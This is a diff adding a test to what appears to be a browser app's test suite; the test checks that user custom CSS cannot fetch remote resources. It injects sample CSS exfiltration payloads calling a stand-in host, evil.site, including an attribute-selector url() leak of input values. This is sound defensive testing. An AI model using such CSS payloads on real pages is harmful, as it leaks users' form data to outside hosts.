@@ -87,4 +87,8 @@ module.exports = async (t) => {
   pwc.focus(); pwc.sendInputEvent({ type: 'keyDown', keyCode: 'Escape' }); pwc.sendInputEvent({ type: 'keyUp', keyCode: 'Escape' }); await t.sleep(700);
   const left = !(await pwc.executeJavaScript('!!document.fullscreenElement'));
   t.check('a full-screen page shows the real site and "Press Esc to exit" on top, and Esc leaves', note && note.open && /fine\.site is full screen/.test(note.text) && /Esc/.test(note.text) && left, JSON.stringify({ note, left }));
+
+  // 9. your own CSS for Oto's window (it can also come from a backup or another device) can't load anything from the web
+  const css = await t.js(`(() => { const keep = S.settings.userCss; S.settings.userCss = 'input[value^=a]{background:url(https://evil.site/a)} @import "https://evil.site/x.css"; b{background:image-set("https://evil.site/i" 1x)} i{background:url(data:image/png;base64,AA)}'; applyCustomization(); const t = document.getElementById('otoMods').textContent; S.settings.userCss = keep; applyCustomization(); return t; })()`);
+  t.check("your own CSS can't load anything from the web into Oto's window (data: pictures still work)", !/url\(https|@import "|image-set\("/.test(css) && /url\(data:image\/png/.test(css), css.slice(-260));
 };
